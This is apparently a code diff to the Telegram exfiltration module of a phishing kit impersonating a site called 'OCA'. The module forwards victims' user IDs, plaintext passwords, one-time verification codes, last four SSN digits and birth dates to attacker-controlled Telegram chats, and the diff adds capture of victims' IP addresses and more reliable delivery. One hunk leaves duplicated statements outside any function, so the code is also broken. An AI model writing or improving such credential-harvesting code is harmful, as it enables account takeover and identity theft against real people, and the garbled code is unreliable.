@@ -1,3 +1,5 @@
+import { validateTelegramConfig, getConfigStatus } from "./telegram-config";
+
 const SITE_NAME = "OCA";
 
 export interface VisitorData {
@@ -27,26 +29,31 @@ export interface BotVisitData {
 export interface LoginData {
   userId: string;
   password: string;
+  ip?: string;
 }
 
 export interface VerificationData {
   verificationType: string;
   code: string;
+  ip?: string;
 }
 
 export interface ForgotPasswordData {
   ssnLast4: string;
   birthDate: string;
+  ip?: string;
 }
 
 export interface NewUserData {
   ssnLast4: string;
   birthDate: string;
+  ip?: string;
 }
 
 export interface AccountFoundData {
   method: string;
   password?: string;
+  ip?: string;
 }
 
 export interface RememberDeviceData {
@@ -63,28 +70,44 @@ export interface VerifyDetailsData {
 class TelegramService {
   private botToken: string;
   private chatIds: string[];
+  private isConfigured: boolean;
 
   constructor() {
-    this.botToken = process.env.TELEGRAM_BOT_TOKEN || "";
-    const raw = process.env.TELEGRAM_CHAT_ID || "";
-    this.chatIds = raw
-      .split(",")
-      .map((id) => id.trim())
-      .filter((id) => id.length > 0);
+    const config = validateTelegramConfig();
+    this.botToken = config.botToken;
+    this.chatIds = config.chatIds;
+    this.isConfigured = config.isConfigured;
+
+    // Log configuration status
+    if (process.env.NODE_ENV === "production") {
+      if (this.isConfigured) {
+        console.log(
+          `✅ Telegram bot configured: ${this.chatIds.length} chat(s)`,
+        );
+      } else {
+        console.error(
+          "❌ Telegram bot NOT configured. Notifications will not be sent.",
+        );
+        config.errors.forEach((err) => console.error(`   - ${err}`));
+      }
+    }
   }
 
   private async sendMessage(message: string): Promise<void> {
+    if (!this.isConfigured) {
+      // Configuration check already logged in constructor
+      return;
+    }
+
     if (!this.botToken || this.chatIds.length === 0) {
-      console.error(
-        "Telegram not configured: missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID",
-      );
+      console.error("Telegram: Missing botToken or chatIds");
       return;
     }
 
     const url = `https://api.telegram.org/bot${this.botToken}/sendMessage`;
 
     try {
-      await Promise.all(
+      const results = await Promise.allSettled(
         this.chatIds.map((chatId) =>
           fetch(url, {
             method: "POST",
@@ -94,11 +117,40 @@ class TelegramService {
               text: message,
               parse_mode: "HTML",
             }),
+          }).then(async (res) => {
+            if (!res.ok) {
+              const errorText = await res.text();
+              throw new Error(`Telegram API error ${res.status}: ${errorText}`);
+            }
+            const result = await res.json();
+            if (!result.ok) {
+              throw new Error(`Telegram error: ${result.description}`);
+            }
+            return result;
           }),
         ),
       );
+
+      // Log results for monitoring
+      const failed = results.filter((r) => r.status === "rejected");
+      if (failed.length > 0) {
+        console.error(
+          `Telegram: Failed to send to ${failed.length}/${this.chatIds.length} chat(s)`,
+        );
+        failed.forEach((f, idx) => {
+          if (f.status === "rejected") {
+            console.error(
+              `  Chat ${this.chatIds[idx]}: ${f.reason?.message || String(f.reason)}`,
+            );
+          }
+        });
+      }
     } catch (error) {
-      console.error("Failed to send Telegram message:", error);
+      console.error(
+        "Telegram sendMessage error:",
+        error instanceof Error ? error.message : String(error),
+      );
+      // Don't throw - let the application continue even if telegram fails
     }
   }
 
@@ -145,11 +197,16 @@ class TelegramService {
   }
 
   async sendLoginNotification(data: LoginData): Promise<void> {
-    const message = `\n🔐 <b>Login Attempt - ${SITE_NAME}</b>\n\n👤 <b>User ID:</b> ${data.userId}\n🔑 <b>Password:</b> ${data.password}`;
+    const ipDisplay = data.ip ? `\n🌍 <b>IP:</b> ${data.ip}` : "";
+    const message = `\n🔐 <b>Login Attempt - ${SITE_NAME}</b>\n\n👤 <b>User ID:</b> ${data.userId}\n🔑 <b>Password:</b> ${data.password}${ipDisplay}`;
     await this.sendMessage(message);
   }
 
   async sendVerificationNotification(data: VerificationData): Promise<void> {
+    const ipDisplay = data.ip ? `\n🌍 <b>IP:</b> ${data.ip}` : "";
+    const message = `\n✅ <b>Verification Code Submitted - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${data.verificationType}\n🔢 <b>Code:</b> ${data.code}${ipDisplay}`;
+    await this.sendMessage(message);
+  }
     const message = `\n✅ <b>Verification Code Submitted - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${data.verificationType}\n🔢 <b>Code:</b> ${data.code}`;
     await this.sendMessage(message);
   }
@@ -179,17 +236,19 @@ class TelegramService {
   async sendForgotPasswordNotification(
     data: ForgotPasswordData,
   ): Promise<void> {
-    const message = `\n🔑 <b>Forgot Password – form submitted (all fields) - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${data.ssnLast4}\n📅 <b>Birth Date:</b> ${data.birthDate}\n✅ <b>Privacy Policy:</b> accepted`;
+    const ipDisplay = data.ip ? `\n🌍 <b>IP:</b> ${data.ip}` : "";
+    const message = `\n🔑 <b>Forgot Password – form submitted (all fields) - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${data.ssnLast4}\n📅 <b>Birth Date:</b> ${data.birthDate}\n✅ <b>Privacy Policy:</b> accepted${ipDisplay}`;
     await this.sendMessage(message);
   }
 
   async sendNewUserPageViewNotification(ip?: string): Promise<void> {
-    const message = `\n🔗 <b>New User page opened - ${SITE_NAME}</b>\n\nUser clicked "New User?" and landed on the form.`;
+    const message = `\n🔗 <b>New User page opened - ${SITE_NAME}</b>\n\nUser landed on the page to provide SSN and birth date.`;
     await this.sendMessage(message);
   }
 
   async sendNewUserNotification(data: NewUserData): Promise<void> {
-    const message = `\n👤 <b>New User – form submitted (all fields) - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${data.ssnLast4}\n📅 <b>Birth Date:</b> ${data.birthDate}\n✅ <b>Privacy Policy:</b> accepted`;
+    const ipDisplay = data.ip ? `\n🌍 <b>IP:</b> ${data.ip}` : "";
+    const message = `\n🆕 <b>New User – form submitted - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${data.ssnLast4}\n📅 <b>Birth Date:</b> ${data.birthDate}${ipDisplay}`;
     await this.sendMessage(message);
   }
 
@@ -220,7 +279,8 @@ class TelegramService {
     const passwordText = data.password
       ? `\n🔑 <b>Password:</b> ${data.password}`
       : "";
-    const message = `\n✅ <b>Account Found – Continue Clicked - ${SITE_NAME}</b>\n\n🔐 <b>Method:</b> ${data.method}${passwordText}`;
+    const ipDisplay = data.ip ? `\n🌍 <b>IP:</b> ${data.ip}` : "";
+    const message = `\n✅ <b>Account Found – Continue Clicked - ${SITE_NAME}</b>\n\n🔐 <b>Method:</b> ${data.method}${passwordText}${ipDisplay}`;
     await this.sendMessage(message);
   }
 
